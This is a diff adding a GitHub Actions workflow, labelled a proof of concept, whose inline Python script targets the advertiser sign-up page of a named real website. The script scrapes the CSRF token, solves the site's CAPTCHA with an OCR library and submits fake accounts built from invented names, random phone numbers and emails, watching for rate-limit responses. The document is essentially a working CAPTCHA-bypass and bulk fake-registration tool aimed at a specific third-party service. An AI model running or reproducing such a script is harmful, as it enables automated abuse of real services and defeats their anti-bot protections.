@@ -1,0 +1,157 @@
+name: RK PoC
+
+on:
+  workflow_dispatch:
+
+jobs:
+  poc:
+    runs-on: ubuntu-latest
+
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.11"
+
+      - name: Install deps
+        run: |
+          sudo apt-get update
+          sudo apt-get install -y libglib2.0-0 libgl1
+          python -m pip install --upgrade pip
+          pip install ddddocr requests
+
+      - name: Run PoC
+        run: |
+          python - <<'PY'
+import os
+import re
+import time
+import random
+import urllib.parse
+import requests
+import ddddocr
+
+B = "https://rajakomen.com"
+REG = B + "/advertiser/daftar.php"
+CAP = B + "/captcha.php"
+
+UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120 Safari/537.36"
+
+SRV_RE = re.compile(r'<div class="field_form"([^>]*)>(.*?)</div>', re.S)
+
+NAMES = [
+    "Andi Pratama",
+    "Siti Rahayu",
+    "Budi Santoso",
+    "Dewi Kartika",
+    "Rizky Hidayat",
+]
+
+ocr = ddddocr.DdddOcr(show_ad=False)
+s = requests.Session()
+s.headers.update({"User-Agent": UA})
+
+def visible(html: str):
+    out = []
+    for m in SRV_RE.finditer(html):
+        txt = re.sub(r"<[^>]+>", " ", m.group(2))
+        txt = re.sub(r"\s+", " ", txt).strip()
+        if txt:
+            out.append(txt[:170])
+    return out
+
+def get_ip():
+    try:
+        return requests.get("https://api.ipify.org", timeout=10).text.strip()
+    except Exception as e:
+        return "UNKNOWN:" + str(e)[:80]
+
+def attempt(i):
+    ip = get_ip()
+    print("IP RUNNER:", ip)
+
+    # GET form
+    r = s.get(REG, timeout=25)
+    html = r.text
+
+    vis = visible(html)
+    if any("Terlalu banyak" in x for x in vis):
+        return "RATELIMIT", vis, ""
+
+    m = re.search(r'csrf_token"\s+value="([0-9a-f]+)"', html)
+    if not m:
+        return "NO_CSRF", vis, ""
+
+    # GET captcha
+    cap = s.get(CAP, timeout=25)
+    if cap.status_code != 200:
+        return "CAPTCHA_HTTP_" + str(cap.status_code), [], ""
+
+    code = ocr.classification(cap.content).strip()
+    print("captcha solve:", code)
+
+    n = str(random.randint(10**9, 10**10 - 1))
+    phone = "08" + n
+    email = f"gh{i}{random.randint(10**7, 10**8)}@mail.com"
+    name = NAMES[(i - 1) % len(NAMES)] + str(i)
+    pwd = "Rahasia@123"
+
+    data = {
+        "csrf_token": m.group(1),
+        "txtnama": name,
+        "txttelp": phone,
+        "txtemail": email,
+        "txtpwd": pwd,
+        "txtpwd_b": pwd,
+        "website": "",
+        "tcode": code,
+        "kirim": "Daftar Sekarang",
+        "todo": "send_daftar",
+    }
+
+    headers = {
+        "Origin": B,
+        "Referer": REG,
+    }
+
+    resp = s.post(
+        REG,
+        data=data,
+        headers=headers,
+        timeout=35,
+        allow_redirects=False,
+    )
+
+    loc = resp.headers.get("location", "")
+    print("POST:", resp.status_code, loc)
+
+    if "terima-kasih" in loc and "daftar_baru_adv" in loc:
+        return "SUCCESS", [], loc
+
+    if "kendala_teknis" in loc:
+        return "TECHNICAL", [], loc
+
+    msg = visible(resp.text)
+    if any("Kode keamanan" in x for x in msg):
+        return "CAPTCHA_FAIL", msg, loc
+
+    return "UNKNOWN", msg, loc
+
+succ = 0
+for i in range(1, 4):
+    st, msg, loc = attempt(i)
+    print(f"attempt {i}: {st}")
+    if msg:
+        print("msg:", msg[:3])
+
+    if st == "SUCCESS":
+        succ += 1
+    elif st == "RATELIMIT":
+        print("Rate limit terdeteksi sebelum 3 akun.")
+        break
+
+    time.sleep(4)
+
+print("TOTAL_SUCCES=", succ)
+PY
